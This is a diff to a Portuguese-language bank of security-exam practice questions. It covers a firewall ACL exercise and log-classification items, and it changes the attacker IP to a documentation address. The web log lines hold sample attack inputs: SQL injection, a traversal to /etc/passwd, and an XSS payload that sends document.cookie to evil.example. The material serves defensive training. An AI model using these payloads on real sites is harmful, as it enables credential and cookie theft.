@@ -75,8 +75,8 @@ window.PBQ = [
     items: [['Impedir que uma planilha com CPFs saia por e-mail externo', 0], ['Marcar um documento como Confidencial e criptografá-lo', 1], ['Guardar os e-mails por 5 anos e depois apagar', 2], ['Preservar e buscar conteúdo para um processo judicial', 3]],
     e: 'DLP bloqueia o vazamento; o rótulo de confidencialidade marca e protege o arquivo; a retenção define por quanto tempo guardar; o eDiscovery atende o jurídico.' },
 
-  { l: 'firewall', s: 1, t: 'fw', q: 'O site da loja fica no servidor web da DMZ e deve receber visitas da internet por HTTPS. Só a rede dos administradores (10.0.50.0/24) pode entrar no servidor por SSH. O IP 45.12.8.77 vem atacando o site e deve ser barrado em tudo. O resto deve ser negado. Monte a ACL.',
-    cols: [['Ação', ['Permitir', 'Negar']], ['Origem', ['Qualquer', '45.12.8.77', '10.0.50.0/24']], ['Destino', ['Qualquer', 'Servidor web']], ['Porta', ['Qualquer', 'TCP 443', 'TCP 22']]],
+  { l: 'firewall', s: 1, t: 'fw', q: 'O site da loja fica no servidor web da DMZ e deve receber visitas da internet por HTTPS. Só a rede dos administradores (10.0.50.0/24) pode entrar no servidor por SSH. O IP 203.0.113.45 vem atacando o site e deve ser barrado em tudo. O resto deve ser negado. Monte a ACL.',
+    cols: [['Ação', ['Permitir', 'Negar']], ['Origem', ['Qualquer', '203.0.113.45', '10.0.50.0/24']], ['Destino', ['Qualquer', 'Servidor web']], ['Porta', ['Qualquer', 'TCP 443', 'TCP 22']]],
     rows: ['Barrar o IP atacante', 'Visitas ao site', 'Administração remota', 'Todo o resto'],
     items: [[1, 1, 0, 0], [0, 0, 1, 1], [0, 2, 1, 2], [1, 0, 0, 0]],
     e: 'O bloqueio do atacante vem primeiro: se a regra do site estivesse acima, o tráfego dele para a 443 casaria com ela e passaria. O SSH fica restrito à rede dos administradores, e a última regra nega tudo o que não foi liberado (negação implícita).' },
@@ -94,8 +94,8 @@ window.PBQ = [
   /* Análise de logs (CySA+): cada item é uma linha de log. */
   { l: 'analise', s: 3, t: 'cat', mono: true, q: 'Trecho do <code>/var/log/auth.log</code> do servidor web. Classifique cada linha.',
     cats: ['Atividade normal', 'Tentativa de força bruta', 'Login suspeito: o ataque deu certo'],
-    items: [['sshd: Failed password for root from 45.12.8.77 port 51234 ssh2', 1], ['sshd: Failed password for invalid user admin from 45.12.8.77 port 51240 ssh2', 1], ['sshd: Accepted publickey for ti.carlos from 10.0.50.12 port 40122 ssh2', 0], ['sshd: Accepted password for deploy from 45.12.8.77 port 52011 ssh2', 2], ['sudo: ti.carlos : TTY=pts/0 ; USER=root ; COMMAND=/usr/bin/apt update', 0]],
-    e: 'O IP externo 45.12.8.77 erra senhas em sequência, inclusive para um usuário que nem existe: força bruta. A linha mais grave é o “Accepted password” para deploy vindo do MESMO IP: o ataque acertou uma senha. Os acessos do ti.carlos vêm da rede interna, com chave, e são rotina.' },
+    items: [['sshd: Failed password for root from 203.0.113.45 port 51234 ssh2', 1], ['sshd: Failed password for invalid user admin from 203.0.113.45 port 51240 ssh2', 1], ['sshd: Accepted publickey for ti.carlos from 10.0.50.12 port 40122 ssh2', 0], ['sshd: Accepted password for deploy from 203.0.113.45 port 52011 ssh2', 2], ['sudo: ti.carlos : TTY=pts/0 ; USER=root ; COMMAND=/usr/bin/apt update', 0]],
+    e: 'O IP externo 203.0.113.45 erra senhas em sequência, inclusive para um usuário que nem existe: força bruta. A linha mais grave é o “Accepted password” para deploy vindo do MESMO IP: o ataque acertou uma senha. Os acessos do ti.carlos vêm da rede interna, com chave, e são rotina.' },
   { l: 'analise', s: 3, t: 'cat', mono: true, q: 'Linhas do log de acesso do site da loja. Classifique cada requisição.',
     cats: ['Acesso normal', 'SQL injection', 'Directory traversal', 'XSS'],
     items: [['GET /produtos?id=42 HTTP/1.1" 200', 0], ['GET /produtos?id=42+UNION+SELECT+usuario,senha+FROM+clientes HTTP/1.1" 403', 1], ["GET /produtos?id=1'+OR+'1'='1 HTTP/1.1\" 403", 1], ['GET /download?arquivo=../../../etc/passwd HTTP/1.1" 403', 2], ['GET /busca?q=<script>fetch("//evil.example/?c="+document.cookie)</script> HTTP/1.1" 403', 3], ['POST /login HTTP/1.1" 302', 0]],
